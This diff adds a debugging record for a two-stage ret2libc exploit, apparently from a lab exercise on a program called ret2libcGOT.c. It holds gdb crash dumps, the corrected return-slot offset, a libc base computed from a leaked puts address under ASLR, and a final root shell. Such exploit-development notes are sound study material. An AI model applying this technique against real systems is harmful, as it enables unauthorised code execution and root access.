@@ -1,0 +1,39 @@
+[debugging record: why stage-2 offset differs from stage-1]
+
+== step 1: wrong assumption (stage-2 offset = 112) -> SIGSEGV at 0x41414141 ==
+system = 0xf7dd0420 binsh = 0xf7f43de8
+Program received signal SIGSEGV, Segmentation fault.
+0x41414141 in ?? ()
+CRASH: eip = 0x41414141  esp = 0xffffd2e8
+0xffffd2e8:	0x41414141	0xf7dd0420	0xdeadbeef	0xf7f43de8
+0xffffd2f8:	0x00000000	0xffffd394
+
+Reading the dump (esp at crash):
+  [esp+0] = 0x41414141   <- padding tail (buf+108)
+  [esp+4] = system       <- our chain (buf+112)
+  [esp+8] = 0xdeadbeef   (buf+116)
+  [esp+12]= "/bin/sh"    (buf+120)
+main's leave;ret consumed the return slot at buf+104, which still held
+padding 'A' (0x41414141), because with offset 112 the chain starts at
+buf+112 = (return slot)+8. Conclusion: stage-2 chain must start AT the
+return slot, i.e. offset = 104 (0x68), exactly 8 less than stage-1.
+
+== step 2: watch main's ret on both visits (breakpoint at 0x08048695) ==
+probe line2 uses the WRONG 112-offset chain
+Breakpoint 1 at 0x8048695: file ret2libcGOT.c, line 30.
+Breakpoint 1, 0x08048695 in main () at ret2libcGOT.c:30
+1st ret: esp=0xffffd2dc, [esp] (return slot) = 0x8048460  (puts@plt -> leak chain OK)
+Breakpoint 1, 0x08048695 in main () at ret2libcGOT.c:30
+2nd ret: esp=0xffffd2e4, [esp] (return slot) = 0x41414141  (0x41414141 = padding, WRONG)
+Program received signal SIGSEGV, Segmentation fault.
+0x41414141 in ?? ()
+final: eip = 0x41414141
+
+== step 3: leaked puts vs /proc/<pid>/maps cross-check (ASLR on) ==
+leaked puts   = 0xf7da6fa0
+computed base = 0xf7d2f000
+actual base   = 0xf7d2f000
+match?        = True
+
+== step 4: corrected stage-2 offset 0x68 -> shell ==
+b'PWNED_FIXED\nuid=0(root) gid=0(root) groups=0(root)\n'
